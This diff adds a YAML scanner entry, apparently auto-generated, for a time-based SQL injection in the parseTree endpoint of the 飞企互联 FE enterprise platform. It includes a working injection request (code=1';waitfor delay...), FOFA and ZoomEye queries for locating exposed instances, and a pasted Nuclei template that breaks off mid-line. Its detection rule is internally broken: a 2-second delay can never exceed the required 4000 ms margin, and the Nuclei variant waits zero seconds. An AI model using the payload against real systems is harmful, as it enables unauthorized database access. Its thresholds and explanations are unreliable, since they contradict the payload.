@@ -1,0 +1,95 @@
+Id:
+VulnIde: 'vuln-Tss-0512-3'
+Name: '飞企互联-FE企业运营管理平台-SQL注入-parsetree'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/common/parseTree.js%70?code=1%27;1--'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/common/parseTree.js%70?code=1%27;waitfor+delay+%270:0:2%27--'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 4000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 产品简介
+
+  飞企互联的FE企业运营管理平台是一款基于先进技术的云工作台，采用云计算、智能化、大数据、物联网和移动互联网等技术，以支撑企业的数字化转型。
+
+
+
+
+
+  0x02 漏洞概述
+
+  飞企互联的FE企业运营管理平台中的 parsetree 接口存在SQL注入漏洞，该漏洞使得攻击者可以通过构造精心设计的恶意SQL语句，成功执行未经授权的数据库操作。此漏洞可能导致敏感信息泄露、数据库被篡改或其他安全风险。
+
+  0x03 网络测绘
+
+
+  fofa: app="飞企互联-FE企业运营管理平台"
+  Zoomeye: 'iconhash: "e90223165de1b1c7ae95336f10c3fe5d"'
+
+  0x04 漏洞复现
+
+
+
+
+
+  
+
+
+  GET /common/parseTree.js%70?code=1%27;waitfor+delay+%270:0:2%27-- HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0
+  Connection: close
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Encoding: gzip, deflate
+
+  0x05 Nuclei
+
+
+  id: fe-parsetree-sqli
+
+  info:
+  name: 飞企互联-FE企业运营管理平台-parsetree-sql注入
+  author: rain
+  severity: high
+  metadata:
+  fofa: app="飞企互联-FE企业运营管理平台" || body="fe-font.css" || app="FE-协作平台"
+  Zoomeye: 'iconhash: "e90223165de1b1c7ae95336f10c3fe5d"'
+
+  http:
+  - raw:
+  - |
+  GET /common/parseTree.js%70?code=1%27;waitfor+delay+%270:0:0%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=
+  【判定依据（耗时基线）】载荷里是**重负载**表达式（`waitfor+delay+%270:0:2%27` 这类需要大量计算/延时的构造），注入请求耗时 ≥ 基线请求（同请求、把重负载表达式换成常量 `1`）耗时 + 4000ms 即判定。用同一次扫描的实测基线，避免绝对阈值在慢网络误报。
+  【已知边界】目标侧缓存/限流/抖动会干扰；数据库对重负载函数的支持因方言而异。
+  【语料来源】xsssql（xsssql/aid-6661）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
